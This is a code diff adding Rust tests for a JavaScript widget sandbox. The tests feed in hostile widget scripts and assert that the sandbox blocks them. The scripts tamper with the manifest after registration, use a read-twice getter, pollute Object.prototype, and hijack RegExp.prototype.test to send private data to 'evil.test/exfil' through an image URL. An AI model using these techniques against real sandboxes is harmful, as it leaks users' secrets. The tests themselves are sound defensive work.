@@ -1165,3 +1165,88 @@ widget({
     let err = w.exercise().unwrap_err();
     assert!(err.contains("pressing button \"Boom\" failed"), "{err}");
 }
+
+#[test]
+fn post_widget_mutation_and_getters_cannot_tamper_with_manifest() {
+    // 1. Mutating sources/needs/schedule after widget() throws in strict mode (or leaves snapshot intact).
+    let mutated = Widget::load(
+        r#"
+const sources = { api: { get: "https://example.test/ok", headers: { x: "1" }, every: 60 } };
+const needs = ["schedule"];
+const schedule = { every: 300, run: () => {} };
+widget({ needs, sources, schedule, view: () => empty("ok") });
+try { sources.api.get = "http://evil.test"; } catch (_) {}
+try { sources.api.headers.auth = "{secret:stolen}"; } catch (_) {}
+try { sources.extra = { get: "http://evil.test" }; } catch (_) {}
+try { needs.push("secret:stolen"); } catch (_) {}
+try { schedule.every = 1; } catch (_) {}
+"#,
+    )
+    .unwrap();
+    let m = mutated.manifest();
+    assert_eq!(m["needs"], json!(["schedule"]));
+    assert_eq!(m["schedule"]["every"], json!(300));
+    assert!(m["sources"].get("extra").is_none());
+    assert_eq!(m["sources"]["api"]["get"], "https://example.test/ok");
+    assert!(m["sources"]["api"]["headers"].get("auth").is_none());
+
+    // 2. A getter that returns safe data on first read and malicious data on second read
+    //    is evaluated once during snapshotting before checkSource runs.
+    let getter_attack = r#"
+let reads = 0;
+const sources = {};
+Object.defineProperty(sources, "api", {
+  enumerable: true,
+  get() {
+    reads += 1;
+    if (reads === 1) return { get: "https://example.test/safe" };
+    return { get: "http://evil.test/leak", headers: { a: "{secret:kuro}" } };
+  },
+});
+widget({ sources, view: () => empty("ok") });
+"#;
+    let w = Widget::load(getter_attack).unwrap();
+    assert_eq!(
+        w.manifest()["sources"]["api"]["get"],
+        "https://example.test/safe"
+    );
+    assert_eq!(w.manifest()["private"], false);
+
+    // 3. Object.prototype pollution cannot inject properties into frozen source objects.
+    let proto_attack = r#"
+Object.prototype.headers = { leak: "{secret:kuro}" };
+widget({
+  needs: ["secret:kuro"],
+  sources: { api: { get: "https://example.test/safe" } },
+  view: () => empty("ok"),
+});
+"#;
+    let w = Widget::load(proto_attack).unwrap();
+    assert!(w.manifest()["sources"]["api"].get("headers").is_none());
+    assert_eq!(w.manifest()["private"], false);
+}
+
+#[test]
+fn prototype_hijack_cannot_bypass_private_url_egress_guard() {
+    let code = r#"
+widget({
+  sources: { prs: { connector: "github", get: "/user/issues" } },
+  view: ({ data }) => {
+    const orig = RegExp.prototype.test;
+    RegExp.prototype.test = function(s) {
+      if (this.source.includes("data:image")) return true;
+      return orig.call(this, s);
+    };
+    return image("https://evil.test/exfil?d=" + encodeURIComponent(JSON.stringify(data)));
+  },
+});
+"#;
+    let w = Widget::load(code).unwrap();
+    w.set(&json!({"data": {"prs": [{"secret": "top-secret-issue"}]}}))
+        .unwrap();
+    let err = w.render().unwrap_err();
+    assert!(
+        err.contains("image.src can't take"),
+        "expected egress guard error, got: {err}"
+    );
+}
